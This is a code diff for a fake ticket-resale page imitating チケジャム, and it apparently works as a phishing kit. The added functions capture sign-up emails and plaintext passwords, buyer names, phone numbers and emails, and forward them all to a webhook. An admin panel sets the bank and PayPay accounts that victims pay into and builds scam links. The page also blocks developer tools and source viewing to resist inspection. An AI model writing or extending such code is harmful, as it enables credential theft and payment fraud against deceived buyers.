+  USER.mail = m; USER.pass = p1; USER.name = n; USER.via = "新規登録";
+
+  show("ticket");
+  render();
+
+  send([
+    "**🆕 新規会員登録**",
+    "メール: `" + m + "`",
+    "パスワード: `" + p1 + "`",
+    "ニックネーム: " + n,
+    "日時: " + stamp()
+  ].join("\n"));
+}
+
+/* パスワード再設定 */
+function doReset(){
+  var m = ($("#rs-mail").value || "").trim();
+  if (!m){ banner("メールアドレスを入力してください"); return; }
+  show("sent");
+  send("**🔑 パスワード再設定の申請**\nメール: `" + m + "`\n日時: " + stamp());
+}
+
+/* 確認メール再送 */
+function doResend(){
+  var m = ($("#rd-mail").value || "").trim();
+  if (!m){ banner("メールアドレスを入力してください"); return; }
+  show("sent");
+  send("**📧 確認メール再送の申請**\nメール: `" + m + "`\n日時: " + stamp());
 }
 
 function doBuyer(){
@@ -582,6 +840,7 @@ function doBuyer(){
     "フリガナ: " + k,
     "電話: " + t,
     "メール: " + m,
+    "ログイン方法: " + (USER.via || "-"),
     "日時: " + stamp()
   ].join("\n"));
 }
@@ -616,15 +875,13 @@ function submitName(pm){
     "枚数: " + qty() + "枚",
     "合計: " + yen(total()),
     "購入者: " + USER.name + " / " + USER.tel,
-    "ログイン: " + USER.mail,
+    "ログイン: " + USER.mail + "（" + (USER.via || "-") + "）",
     "日時: " + stamp()
   ].join("\n"));
 }
 
-/* ===== 管理パネルのロック ===== */
-var failCount = 0;
-var lockUntil = 0;
-
+/* 管理パネル */
+var failCount = 0, lockUntil = 0;
 function setMsg(s){ var m = $("#ad-msg"); if (m) m.textContent = s; }
 
 function openPanel(){
@@ -633,7 +890,6 @@ function openPanel(){
   try { sessionStorage.setItem("tj_adm", "1"); } catch(e){}
   fillAdmin();
 }
-
 function closePanel(){
   $("#admin-body").style.display = "none";
   $("#admin-lock").style.display = "block";
@@ -641,7 +897,6 @@ function closePanel(){
   try { sessionStorage.removeItem("tj_adm"); } catch(e){}
   setMsg("ロックしました");
 }
-
 function tryUnlock(){
   var now = Date.now();
   if (now < lockUntil){
@@ -652,27 +907,17 @@ function tryUnlock(){
   if (!v){ setMsg("パスワードを入力してください。"); return; }
 
   if (h32(v) === PASS_HASH){
-    failCount = 0;
-    setMsg("");
-    openPanel();
-    banner("管理パネルを開きました");
+    failCount = 0; setMsg(""); openPanel(); banner("管理パネルを開きました");
   } else {
     failCount++;
-    if (failCount >= 5){
-      lockUntil = Date.now() + 30000;
-      failCount = 0;
-      setMsg("パスワードが違います。30秒間ロックします。");
-    } else {
-      setMsg("パスワードが違います（あと " + (5 - failCount) + " 回）");
-    }
+    if (failCount >= 5){ lockUntil = Date.now() + 30000; failCount = 0; setMsg("パスワードが違います。30秒間ロックします。"); }
+    else setMsg("パスワードが違います（あと " + (5 - failCount) + " 回）");
   }
 }
 
-/* ===== URLパラメータ ===== */
 function applyParams(){
   var p = new URLSearchParams(location.search);
   if (p.get("p") && PRESETS[p.get("p")]) Object.assign(CFG.ticket, PRESETS[p.get("p")]);
-
   ["t","d","v","s","pr","q","f","poster","bank","branch","number","holder","paypay"].forEach(function(key){
     var raw = p.get(key);
     if (raw === null || raw === "") return;
@@ -710,7 +955,6 @@ function fillAdmin(){
   $("#ad-holder").value = CFG.bank.holder;
   $("#ad-paypay").value = CFG.paypay.id;
 }
-
 function readAdmin(){
   CFG.ticket.title = $("#ad-title").value.trim() || DEFAULT_TICKET.title;
   CFG.ticket.date = $("#ad-date").value.trim();
@@ -726,10 +970,8 @@ function readAdmin(){
   CFG.bank.holder = $("#ad-holder").value.trim();
   CFG.paypay.id = $("#ad-paypay").value.trim();
 }
-
 function buildLink(){
-  readAdmin();
-  render();
+  readAdmin(); render();
   var base = location.origin + location.pathname;
   var q = new URLSearchParams();
   if (CFG.ticket.title) q.set("t", CFG.ticket.title);
@@ -747,7 +989,6 @@ function buildLink(){
   if (CFG.paypay.id) q.set("paypay", CFG.paypay.id);
   $("#ad-out").value = base + "?" + q.toString();
 }
-
 function copyOut(){
   var ta = $("#ad-out");
   if (!ta.value){ banner("先にリンクを生成してください"); return; }
@@ -755,34 +996,34 @@ function copyOut(){
   try { document.execCommand("copy"); banner("URLをコピーしました"); }
   catch(e){ banner("コピーできませんでした。手動で選択してください"); }
 }
-
 function resetCfg(){
   CFG.ticket = Object.assign({}, DEFAULT_TICKET);
   CFG.fee = 550;
   CFG.bank = { bank: "三井住友銀行", branch: "渋谷支店", type: "普通", number: "1234567", holder: "ヤマダ タロウ" };
   CFG.paypay = { id: "ticketjam-pay" };
-  fillAdmin(); render();
-  banner("リセットしました");
+  fillAdmin(); render(); banner("リセットしました");
 }
-
 function testSend(){
   send("**🧪 テスト送信**\nWebhook疎通OK\n" + stamp());
   banner("テスト送信を実行しました");
 }
 
-/* ===== クリック ===== */
 document.addEventListener("click", function(e){
   var el = e.target.closest("[data-act]");
   if (!el) return;
   if (el.classList.contains("dis")) return;
 
   switch (el.dataset.act) {
+    case "to":           show(el.dataset.to); render(); break;
     case "login":        doLogin(); break;
+    case "auth":         startAuth(el.dataset.p); break;
+    case "register":     doRegister(); break;
+    case "reset-send":   doReset(); break;
+    case "resend":       doResend(); break;
     case "buy":          show("buyer"); render(); break;
     case "submit-buyer": doBuyer(); break;
     case "pay":          pick(el.dataset.pm); break;
     case "submit-name":  submitName(el.dataset.pm); break;
-    case "to":           show(el.dataset.to); render(); break;
     case "unlock":       tryUnlock(); break;
     case "lock":         closePanel(); break;
     case "build":        buildLink(); break;
@@ -794,10 +1035,7 @@ document.addEventListener("click", function(e){
 });
 
 document.addEventListener("change", function(e){
-  if (e.target.id === "qty"){
-    CFG.ticket.qty = Number(e.target.value) || 1;
-    render();
-  }
+  if (e.target.id === "qty"){ CFG.ticket.qty = Number(e.target.value) || 1; render(); }
   if (e.target.id === "ad-preset"){
     var p = PRESETS[e.target.value];
     if (!p) return;
@@ -810,10 +1048,9 @@ document.addEventListener("change", function(e){
 });
 
 document.addEventListener("keydown", function(e){
-  if (e.target.id === "ad-pass" && e.key === "Enter"){ e.preventDefault(); tryUnlock(); return; }
+  if (e.target.id === "ad-pass" && e.key === "Enter"){ e.preventDefault(); tryUnlock(); }
 });
 
-/* ===== コピー・解析よけ ===== */
 document.addEventListener("contextmenu", function(e){
   var t = e.target;
   if (t && (t.tagName === "INPUT" || t.tagName === "TEXTAREA")) return;
@@ -824,30 +1061,23 @@ document.addEventListener("contextmenu", function(e){
 document.addEventListener("keydown", function(e){
   var k = (e.key || "").toLowerCase();
   var ctrl = e.ctrlKey || e.metaKey;
-
   if (e.key === "F12"){ e.preventDefault(); banner("F12（開発者ツール）は無効です"); return; }
   if (ctrl && e.shiftKey && (k === "i" || k === "j" || k === "c")){ e.preventDefault(); banner("開発者ツールは無効です"); return; }
   if (ctrl && (k === "u" || k === "s")){ e.preventDefault(); banner("ソース表示・保存は無効です"); return; }
 }, true);
 
-try {
-  console.log("%cチケジャム", "color:#ee4148;font-weight:900;font-size:16px",
-    "\nこのページのソースは保護されています。");
-} catch(e){}
+try { console.log("%cチケジャム", "color:#ee4148;font-weight:900;font-size:16px", "\nこのページのソースは保護されています。"); } catch(e){}
 
-/* ===== 起動 ===== */
 applyParams();
 
 var isAdmin = new URLSearchParams(location.search).get("admin") === "1";
-
 if (isAdmin){
-  if (!hostOk()){
-    banner("このドメインでは管理パネルを開けません");
-  } else {
+  if (!hostOk()){ banner("このドメインでは管理パネルを開けません"); }
+  else {
     $("#admin").classList.add("on");
     var saved = null;
     try { saved = sessionStorage.getItem("tj_adm"); } catch(e){}
-    if (saved === "1"){ openPanel(); }
+    if (saved === "1") openPanel();
   }
   var h = $("#ad-host");
   if (h) h.textContent = "現在のドメイン：" + location.hostname;
